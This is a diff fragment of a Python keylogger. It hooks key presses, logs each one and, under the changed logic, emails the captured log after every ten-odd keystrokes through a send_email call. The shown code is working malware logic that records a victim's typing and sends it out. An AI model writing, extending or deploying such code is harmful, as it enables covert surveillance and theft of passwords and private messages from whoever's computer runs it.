@@ -17,24 +17,32 @@ formatter = logging.Formatter(
     datefmt='%m-%d-%Y %H:%M'
 )
 
-#Handler
+#handler
 handler.setFormatter(formatter)
 logger.addHandler(handler)
 
 keys = ''
-
+count = 0
+# On Press function - This function runns everytime a key is pressed
+logger.info('START')
 def on_press(key):
+
+
     print(key)
     global keys, count 
-    keys += str(key)
+    keys = str(key)
+    count +=1
 
     logger.info(keys)
 
-    if len(keys) > 280:
+    print(f"COUNT: {count}")
+    if count > 10:
         logger.info('Sent by email')
+        logger.info('DONE')
         log_content = log_buffer.getvalue()
         send_email(log_content)
         keys=''
+        count=0
 
 try: 
     print('Listening the keys...')
